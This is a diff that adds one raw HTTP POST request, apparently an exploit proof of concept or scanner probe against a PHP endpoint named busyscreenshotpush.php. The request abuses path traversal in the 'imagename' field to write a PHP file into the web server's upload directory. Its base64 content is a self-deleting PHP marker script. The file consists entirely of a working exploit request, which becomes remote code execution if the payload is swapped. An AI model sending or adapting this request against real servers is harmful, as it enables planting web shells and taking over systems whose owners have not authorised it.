@@ -1,0 +1,9 @@
+POST /php/busyscreenshotpush.php HTTP/1.1
+Host: 
+User-Agent: Mozilla/5.0 (Windows NT 10.0; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/71.0.3578.98 Safari/537.36
+Content-Length: 183
+Content-Type: application/x-www-form-urlencoded
+Cookie: 
+Accept-Encoding: gzip
+
+jsondata[caller]=1&jsondata[callee]=1&jsondata[imagename]=..\..\..\Wnmp\WWW\upload\1_0_xpatqtml.php&jsondata[imagecontent]=PD9waHAgZWNobyAib3Nqc2ZreG8iOyB1bmxpbmsoX19GSUxFX18pOyA/Pg==
